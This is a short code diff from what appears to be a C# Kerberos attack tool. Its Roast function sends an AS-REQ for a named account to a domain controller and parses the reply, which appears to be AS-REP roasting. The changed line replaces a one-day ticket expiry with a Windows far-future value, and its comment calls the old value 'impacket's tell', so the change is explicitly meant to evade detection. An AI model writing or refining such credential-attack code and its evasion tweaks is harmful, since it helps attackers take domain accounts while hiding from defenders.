@@ -2222,7 +2222,7 @@ switch (args[0])
         static void Roast(string kdcHost, string realm, string account)
         {
             uint nonce = (uint)(Random.Shared.Next() & 0x7FFFFFFF);
-            DateTimeOffset till = DateTimeOffset.UtcNow.AddDays(1);
+            DateTimeOffset till = KerberosClient.WindowsForeverTill; // Windows far-future sentinel, not now+1day (impacket's tell)
 
             byte[] reply = KerberosTcpClient.SendReceive(kdcHost, AsReq.Build(realm, account, nonce, till));
             KerberosResponse resp = KerberosResponse.Parse(reply);
